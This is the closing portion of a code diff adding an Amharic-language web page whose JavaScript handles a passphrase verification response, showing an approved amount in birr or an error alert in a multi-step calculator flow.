+        if (data.status === 'approved') {
+          document.getElementById('approvedAmount').textContent = formatETB(data.amount || calcState.amount);
+          document.getElementById('finalRefId').textContent = `ማጣቀሻ: ${data.sessionId}`;
+          goToStep(7);
+        } else {
+          showAlert('passphraseAlert', data.message || 'የተሳሳተ ይለፍ ቃል አስገብተዋል፣ እባክዎ እንደገና ይሞክሩ።');
+        }
+      } catch (err) {
+        hideSpinner();
+        showAlert('passphraseAlert', err.message || 'ይለፍ ቃል በማረጋገጥ ላይ የኔትወርክ ስህተት ተፈጥሯል።');
+      }
+    }
+
+    updateCalculator();
+  </script>
+</body>
+</html>
